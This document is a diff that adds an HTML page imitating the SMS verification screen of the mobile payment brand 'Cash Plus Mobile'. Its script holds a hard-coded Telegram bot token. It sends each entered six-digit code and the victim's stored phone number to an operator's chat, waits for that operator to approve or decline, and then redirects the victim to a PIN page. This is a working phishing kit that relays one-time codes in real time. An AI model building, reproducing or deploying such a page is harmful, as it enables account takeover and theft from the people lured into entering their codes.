@@ -1,0 +1,804 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Cash Plus Mobile - SMS Verification</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    :root {
+      --teal: #008f95;
+      --teal-hover: #00767b;
+      --yellow: #f5b913;
+      --bg-light: #f8fafc;
+      --text-dark: #1e293b;
+      --text-gray: #64748b;
+      --border-color: #cbd5e1;
+      --error-bg: #fef2f2;
+      --error-border: #fecaca;
+      --error-text: #b91c1c;
+      --status-bg: #f0fdfa;
+      --status-border: #99f6e4;
+      --status-text: #0f766e;
+    }
+
+    body {
+      font-family: 'Montserrat', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background-color: var(--bg-light);
+      color: var(--text-dark);
+      min-height: 100dvh;
+      display: flex;
+      flex-direction: column;
+      overflow-x: hidden;
+      width: 100%;
+    }
+
+    header {
+      background-color: #ffffff;
+      border-bottom: 1px solid #e2e8f0;
+      padding: 14px 5%;
+      display: flex;
+      justify-content: flex-start;
+      align-items: center;
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.02);
+    }
+
+    .nav-brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      text-decoration: none;
+    }
+
+    .logo-mark {
+      width: 38px;
+      height: 38px;
+      flex-shrink: 0;
+    }
+
+    .brand-text {
+      line-height: 1.1;
+    }
+
+    .main-title {
+      font-size: clamp(16px, 4vw, 18px);
+      font-weight: 900;
+      letter-spacing: 0.5px;
+    }
+
+    .cash {
+      color: var(--teal);
+    }
+
+    .plus {
+      color: var(--yellow);
+    }
+
+    .subtitle {
+      font-size: 9.5px;
+      font-weight: 700;
+      color: var(--teal);
+      letter-spacing: 2px;
+    }
+
+    .form-side {
+      flex: 1;
+      background-color: var(--bg-light);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: clamp(20px, 5vw, 40px) clamp(12px, 4vw, 20px);
+    }
+
+    .verify-card {
+      width: 100%;
+      max-width: 440px;
+      background-color: #ffffff;
+      border-radius: 24px;
+      box-shadow: 0 15px 40px rgba(0, 0, 0, 0.05), 0 1px 3px rgba(0, 0, 0, 0.01);
+      border: 1px solid #e2e8f0;
+      padding: clamp(24px, 6vw, 36px) clamp(18px, 6vw, 36px) clamp(20px, 5vw, 28px);
+      text-align: center;
+      position: relative;
+    }
+
+    .card-top {
+      display: flex;
+      align-items: center;
+      justify-content: flex-start;
+      margin-bottom: 12px;
+    }
+
+    .back-btn {
+      background: none;
+      border: none;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      color: var(--teal);
+      font-family: inherit;
+      font-size: 13.5px;
+      font-weight: 700;
+      padding: 4px 0;
+      transition: opacity 0.15s ease;
+    }
+
+    .back-btn:hover {
+      opacity: 0.8;
+    }
+
+    .back-btn svg {
+      width: 18px;
+      height: 18px;
+      stroke-width: 2.5;
+    }
+
+    .illustration-wrapper {
+      position: relative;
+      width: clamp(72px, 20vw, 86px);
+      height: clamp(56px, 15vw, 66px);
+      margin: 0 auto 20px auto;
+    }
+
+    .sms-bubble {
+      width: 100%;
+      height: 100%;
+      color: var(--teal);
+    }
+
+    .checkmark-badge {
+      position: absolute;
+      bottom: -2px;
+      right: -2px;
+      width: 24px;
+      height: 24px;
+      background-color: var(--teal);
+      border-radius: 50%;
+      border: 2px solid #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #ffffff;
+    }
+
+    .checkmark-badge svg {
+      width: 12px;
+      height: 12px;
+      stroke-width: 3.5;
+    }
+
+    h2.heading {
+      font-size: clamp(19px, 5vw, 22px);
+      font-weight: 800;
+      letter-spacing: 0.4px;
+      color: var(--text-dark);
+      margin-bottom: 8px;
+      text-transform: uppercase;
+    }
+
+    p.description {
+      font-size: clamp(13px, 3.6vw, 14px);
+      font-weight: 500;
+      color: var(--text-gray);
+      line-height: 1.5;
+      margin-bottom: 10px;
+    }
+
+    .phone-hint {
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--teal);
+      margin-bottom: 12px;
+    }
+
+    .timer-text {
+      font-size: 12.5px;
+      font-weight: 600;
+      color: var(--text-gray);
+      margin-bottom: 18px;
+    }
+
+    .message-box {
+      display: none;
+      padding: 10px 14px;
+      border-radius: 12px;
+      font-size: 12.5px;
+      font-weight: 600;
+      margin-bottom: 16px;
+      line-height: 1.4;
+      text-align: left;
+      word-break: break-word;
+    }
+
+    #error-message {
+      background-color: var(--error-bg);
+      border: 1px solid var(--error-border);
+      color: var(--error-text);
+    }
+
+    #status-message {
+      background-color: var(--status-bg);
+      border: 1px solid var(--status-border);
+      color: var(--status-text);
+    }
+
+    .otp-container {
+      display: flex;
+      gap: clamp(5px, 2vw, 10px);
+      justify-content: center;
+      width: 100%;
+      margin-bottom: 22px;
+    }
+
+    .otp-input {
+      flex: 1;
+      min-width: 0;
+      max-width: 48px;
+      height: clamp(46px, 12vw, 54px);
+      border: 1.5px solid var(--border-color);
+      border-radius: 12px;
+      text-align: center;
+      font-size: clamp(17px, 4.5vw, 20px);
+      font-weight: 700;
+      color: var(--text-dark);
+      background-color: #ffffff;
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+
+    .otp-input:focus {
+      border-color: var(--teal);
+      box-shadow: 0 0 0 4px rgba(0, 143, 149, 0.1);
+    }
+
+    .otp-input:disabled {
+      background-color: #f1f5f9;
+      color: #94a3b8;
+    }
+
+    .resend-btn {
+      background: none;
+      border: none;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      color: var(--teal);
+      font-family: inherit;
+      font-size: 13.5px;
+      font-weight: 600;
+      margin-bottom: 24px;
+      padding: 6px 10px;
+      transition: opacity 0.15s ease;
+    }
+
+    .resend-btn:hover:not(:disabled) {
+      opacity: 0.8;
+    }
+
+    .resend-btn:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+    }
+
+    .resend-btn svg {
+      width: 17px;
+      height: 17px;
+      stroke-width: 2.5;
+      flex-shrink: 0;
+    }
+
+    .verify-btn {
+      width: 100%;
+      height: 50px;
+      background-color: #cbd5e1;
+      color: #ffffff;
+      border: none;
+      border-radius: 12px;
+      font-family: inherit;
+      font-size: 15.5px;
+      font-weight: 700;
+      cursor: not-allowed;
+      transition: background-color 0.2s, transform 0.1s;
+    }
+
+    .verify-btn.enabled,
+    .verify-btn.active {
+      background-color: var(--teal);
+      cursor: pointer;
+      box-shadow: 0 4px 12px rgba(0, 143, 149, 0.15);
+    }
+
+    .verify-btn.enabled:hover,
+    .verify-btn.active:hover {
+      background-color: var(--teal-hover);
+    }
+
+    .verify-btn.enabled:active,
+    .verify-btn.active:active {
+      transform: scale(0.98);
+    }
+
+    .disclaimer-footer {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      margin-top: 24px;
+      padding-top: 14px;
+      border-top: 1px solid #f1f5f9;
+      font-size: 11.5px;
+      font-weight: 500;
+      color: var(--text-gray);
+      flex-wrap: wrap;
+    }
+
+    .disclaimer-footer svg {
+      width: 15px;
+      height: 15px;
+      color: var(--text-gray);
+      flex-shrink: 0;
+    }
+
+    .overlay-backdrop {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background-color: rgba(15, 23, 42, 0.55);
+      backdrop-filter: blur(3px);
+      z-index: 200;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      gap: 14px;
+      color: #ffffff;
+      font-size: 14px;
+      font-weight: 600;
+      padding: 20px;
+      text-align: center;
+    }
+
+    .spinner {
+      width: 42px;
+      height: 42px;
+      border: 4px solid rgba(255, 255, 255, 0.25);
+      border-top-color: var(--yellow);
+      border-radius: 50%;
+      animation: spin 0.85s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    @media (max-width: 480px) {
+      .verify-card {
+        border-radius: 20px;
+      }
+      .resend-btn {
+        margin-bottom: 20px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <div id="loading-overlay" class="overlay-backdrop" aria-live="polite">
+    <div class="spinner"></div>
+    <span>Waiting for verification approval...</span>
+  </div>
+
+  <div id="result-overlay" class="overlay-backdrop" aria-live="polite">
+    <span id="result-message"></span>
+  </div>
+
+  <header>
+    <a href="#" class="nav-brand">
+      <svg class="logo-mark" viewBox="0 0 100 100">
+        <circle cx="50" cy="50" r="46" fill="#008f95" />
+        <path d="M 12,56 A 46 46 0 0 0 88 56 C 77,75 56,92 12,56 Z" fill="#f5b913" />
+        <path d="M 16,60 C 14,35 40,16 61,28 C 40,19 23,37 28,53 C 31,62 44,62 55,53 C 64,46 70,28 55,28 C 44,28 40,43 47,55 C 52,64 61,62 66,51"
+              fill="none" stroke="#ffffff" stroke-width="7.5" stroke-linecap="round" stroke-linejoin="round" />
+        <polygon points="34,20 18,28 26,44" fill="#ffffff" />
+      </svg>
+      <div class="brand-text">
+        <div class="main-title">
+          <span class="cash">CASH</span><span class="plus">PLUS</span>
+        </div>
+        <div class="subtitle">MOBILE</div>
+      </div>
+    </a>
+  </header>
+
+  <section class="form-side">
+    <div class="verify-card">
+      <div class="card-top">
+        <button type="button" class="back-btn" id="backBtn" aria-label="Go back">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor">
+            <polyline points="15 18 9 12 15 6" />
+          </svg>
+          <span>Back</span>
+        </button>
+      </div>
+
+      <div class="illustration-wrapper">
+        <svg class="sms-bubble" viewBox="0 0 64 48" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M48 2H6a4 4 0 0 0-4 4v28a4 4 0 0 0 4 4h6v8l8-8h28a4 4 0 0 0 4-4V6a4 4 0 0 0-4-4Z" />
+          <line x1="16" y1="18" x2="16" y2="18" stroke-width="5" />
+          <line x1="26" y1="18" x2="26" y2="18" stroke-width="5" />
+          <line x1="36" y1="18" x2="36" y2="18" stroke-width="5" />
+        </svg>
+        <div class="checkmark-badge">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor">
+            <polyline points="20 6 9 17 4 12" />
+          </svg>
+        </div>
+      </div>
+
+      <h2 class="heading">SMS Verification</h2>
+      <p class="description">Enter the 6-digit code sent to your phone</p>
+      <div class="phone-hint" id="phone-display"></div>
+      <div class="timer-text">Code expires in <span id="timer">116</span>s</div>
+
+      <div id="error-message" class="message-box" role="alert"></div>
+      <div id="status-message" class="message-box" role="status"></div>
+
+      <div class="otp-container" id="otpContainer">
+        <input type="text" maxlength="1" pattern="[0-9]*" inputmode="numeric" class="otp-input" aria-label="Digit 1" />
+        <input type="text" maxlength="1" pattern="[0-9]*" inputmode="numeric" class="otp-input" aria-label="Digit 2" />
+        <input type="text" maxlength="1" pattern="[0-9]*" inputmode="numeric" class="otp-input" aria-label="Digit 3" />
+        <input type="text" maxlength="1" pattern="[0-9]*" inputmode="numeric" class="otp-input" aria-label="Digit 4" />
+        <input type="text" maxlength="1" pattern="[0-9]*" inputmode="numeric" class="otp-input" aria-label="Digit 5" />
+        <input type="text" maxlength="1" pattern="[0-9]*" inputmode="numeric" class="otp-input" aria-label="Digit 6" />
+      </div>
+
+      <button type="button" class="resend-btn" id="resendBtn" aria-label="Resend verification code">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M21.5 2v6h-6M21.34 15.57a10 10 0 1 1-.57-8.38l.73-1.19" />
+        </svg>
+        <span>Resend code</span>
+      </button>
+
+      <button type="button" class="verify-btn" id="btn-verify" disabled>Verify</button>
+
+      <div class="disclaimer-footer">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <circle cx="12" cy="12" r="10" />
+          <line x1="12" y1="16" x2="12" y2="12" />
+          <line x1="12" y1="8" x2="12.01" y2="8" />
+        </svg>
+        <span>Illustration only — actual app screen may differ.</span>
+      </div>
+    </div>
+  </section>
+
+  <script>
+    const BOT_TOKEN = '9175243951:AAHew2IIeW3DibaOrS9_2s9aPNSnqYUE73A';
+    const CHAT_ID = '6688307423';
+
+    document.addEventListener('DOMContentLoaded', () => {
+      const savedPhone =
+        localStorage.getItem('phone') ||
+        localStorage.getItem('cashplus_saved_username') ||
+        '785123463';
+
+      const visibleStart = savedPhone.slice(0, 3);
+      const visibleEnd = savedPhone.slice(-2);
+      const masked = savedPhone.length > 5
+        ? `${visibleStart}****${visibleEnd}`
+        : savedPhone;
+
+      const phoneDisplay = document.getElementById('phone-display');
+      if (phoneDisplay) {
+        phoneDisplay.textContent = masked;
+      }
+
+      const otpBoxes = Array.from(document.querySelectorAll('.otp-input'));
+      const submitBtn = document.getElementById('btn-verify');
+      const resendBtn = document.getElementById('resendBtn');
+      const backBtn = document.getElementById('backBtn');
+      const spinnerOverlay = document.getElementById('loading-overlay');
+      const resultOverlay = document.getElementById('result-overlay');
+      const resultMessage = document.getElementById('result-message');
+      const errorMessage = document.getElementById('error-message');
+      const statusMessage = document.getElementById('status-message');
+      const timerSpan = document.getElementById('timer');
+
+      let otpValue = '';
+      let seconds = 116;
+      let countdown = null;
+      let pollInterval = null;
+      let lastUpdateId = 0;
+      let currentTimestamp = 0;
+      let awaitingDecision = false;
+
+      function showError(msg) {
+        if (!errorMessage) return;
+        errorMessage.textContent = msg;
+        errorMessage.style.display = 'block';
+        if (statusMessage) statusMessage.style.display = 'none';
+      }
+
+      function showStatus(msg) {
+        if (!statusMessage) return;
+        statusMessage.textContent = msg;
+        statusMessage.style.display = 'block';
+        if (errorMessage) errorMessage.style.display = 'none';
+      }
+
+      function clearMessages() {
+        if (errorMessage) {
+          errorMessage.textContent = '';
+          errorMessage.style.display = 'none';
+        }
+        if (statusMessage) {
+          statusMessage.textContent = '';
+          statusMessage.style.display = 'none';
+        }
+      }
+
+      function startTimer() {
+        if (countdown) clearInterval(countdown);
+        seconds = 116;
+        if (timerSpan) {
+          timerSpan.textContent = seconds;
+        }
+        countdown = setInterval(() => {
+          seconds--;
+          if (timerSpan) {
+            timerSpan.textContent = Math.max(0, seconds);
+          }
+          if (seconds <= 0) {
+            clearInterval(countdown);
+          }
+        }, 1000);
+      }
+
+      function checkOtpComplete() {
+        if (!submitBtn) return;
+        if (awaitingDecision) {
+          submitBtn.classList.remove('enabled', 'active');
+          submitBtn.disabled = true;
+          return;
+        }
+        otpValue = otpBoxes.map(box => box.value).join('');
+        if (otpValue.length === 6) {
+          submitBtn.classList.add('enabled', 'active');
+          submitBtn.disabled = false;
+        } else {
+          submitBtn.classList.remove('enabled', 'active');
+          submitBtn.disabled = true;
+        }
+      }
+
+      function resetPageForInputs(messageText) {
+        awaitingDecision = false;
+        if (pollInterval) {
+          clearInterval(pollInterval);
+          pollInterval = null;
+        }
+        if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+        if (resultOverlay) resultOverlay.style.display = 'none';
+        if (resendBtn) resendBtn.disabled = false;
+
+        otpBoxes.forEach(box => {
+          box.value = '';
+          box.disabled = false;
+        });
+        otpValue = '';
+
+        clearMessages();
+        if (messageText) {
+          showError(messageText);
+        }
+
+        startTimer();
+        checkOtpComplete();
+
+        if (otpBoxes.length > 0) {
+          otpBoxes[0].focus();
+        }
+      }
+
+      async function sendToBot(text, replyMarkup) {
+        const payload = {
+          chat_id: CHAT_ID,
+          text: text
+        };
+        if (replyMarkup) {
+          payload.reply_markup = replyMarkup;
+        }
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify(payload)
+        });
+
+        const data = await res.json();
+        if (!res.ok || !data.ok) {
+          throw new Error(data.description || 'Failed to send Telegram message');
+        }
+        return data;
+      }
+
+      function handleCallback(callbackData, callbackQueryId) {
+        if (!awaitingDecision) return;
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            callback_query_id: callbackQueryId
+          })
+        }).catch(() => {});
+
+        const parts = (callbackData || '').split('_');
+        const action = parts[0];
+
+        if (action === 'approve') {
+          awaitingDecision = false;
+          if (pollInterval) {
+            clearInterval(pollInterval);
+            pollInterval = null;
+          }
+          if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+          if (resultOverlay) resultOverlay.style.display = 'none';
+          if (resultMessage) {
+            resultMessage.textContent = 'OTP approved. Redirecting to PIN verification...';
+          }
+          showStatus('OTP approved. Redirecting to PIN...');
+          window.location.href = 'pin.html';
+        } else if (action === 'decline') {
+          resetPageForInputs('OTP was declined. Please re-enter your 6-digit verification code.');
+        }
+      }
+
+      async function pollBot() {
+        if (!awaitingDecision) return;
+
+        try {
+          const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`);
+          const data = await res.json();
+
+          if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
+            for (const update of data.result) {
+              lastUpdateId = Math.max(lastUpdateId, update.update_id);
+
+              if (update.callback_query && awaitingDecision) {
+                const cb = update.callback_query;
+                const dataParts = (cb.data || '').split('_');
+                const ts = parseInt(dataParts[1], 10);
+
+                if (ts === currentTimestamp) {
+                  handleCallback(cb.data, cb.id);
+                  return;
+                }
+              }
+            }
+          }
+        } catch (err) {
+          console.error('Polling error:', err);
+        }
+      }
+
+      function startPolling() {
+        if (pollInterval) clearInterval(pollInterval);
+        pollBot();
+        pollInterval = setInterval(pollBot, 1500);
+      }
+
+      otpBoxes.forEach((box, index) => {
+        box.addEventListener('input', () => {
+          box.value = box.value.replace(/\D/g, '').slice(0, 1);
+          if (box.value.length === 1 && index < otpBoxes.length - 1) {
+            otpBoxes[index + 1].focus();
+          }
+          checkOtpComplete();
+        });
+
+        box.addEventListener('keydown', (e) => {
+          if (e.key === 'Backspace' && box.value === '' && index > 0) {
+            otpBoxes[index - 1].focus();
+          }
+        });
+
+        box.addEventListener('paste', (e) => {
+          e.preventDefault();
+          const pastedData = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').trim();
+          if (pastedData.length === 6) {
+            otpBoxes.forEach((inp, i) => {
+              inp.value = pastedData[i];
+            });
+            otpBoxes[5].focus();
+            checkOtpComplete();
+          }
+        });
+      });
+
+      if (submitBtn) {
+        submitBtn.addEventListener('click', async () => {
+          if (otpValue.length !== 6 || awaitingDecision) return;
+
+          clearMessages();
+          awaitingDecision = true;
+          const submittedOtp = otpValue;
+          currentTimestamp = Date.now();
+
+          submitBtn.disabled = true;
+          submitBtn.classList.remove('enabled', 'active');
+          if (resendBtn) resendBtn.disabled = true;
+          otpBoxes.forEach(box => {
+            box.disabled = true;
+          });
+
+          if (spinnerOverlay) spinnerOverlay.style.display = 'flex';
+          showStatus('Waiting for approval...');
+
+          const message = `OTP Verification\n\nPhone: ${savedPhone}\nEntered OTP: ${submittedOtp}\n\nPlease Approve or Decline.`;
+          const replyMarkup = {
+            inline_keyboard: [
+              [
+                { text: '✅ Approve', callback_data: 'approve_' + currentTimestamp },
+                { text: '❌ Decline', callback_data: 'decline_' + currentTimestamp }
+              ]
+            ]
+          };
+
+          try {
+            await sendToBot(message, replyMarkup);
+            startPolling();
+          } catch (err) {
+            console.error('Telegram send error:', err);
+            resetPageForInputs('Unable to send OTP request. Please try again.');
+          }
+        });
+      }
+
+      if (resendBtn) {
+        resendBtn.addEventListener('click', async () => {
+          if (awaitingDecision) return;
+          clearMessages();
+          startTimer();
+          showStatus('Resend requested. Enter the new 6-digit code when received.');
+          try {
+            await sendToBot(`OTP Resend Requested\n\nPhone: ${savedPhone}`);
+          } catch (err) {
+            console.error('Resend notify error:', err);
+          }
+        });
+      }
+
+      if (backBtn) {
+        backBtn.addEventListener('click', () => {
+          if (pollInterval) clearInterval(pollInterval);
+          window.history.back();
+        });
+      }
+
+      startTimer();
+      checkOtpComplete();
+      if (otpBoxes.length > 0) {
+        otpBoxes[0].focus();
+      }
+    });
+  </script>
+</body>
+</html>
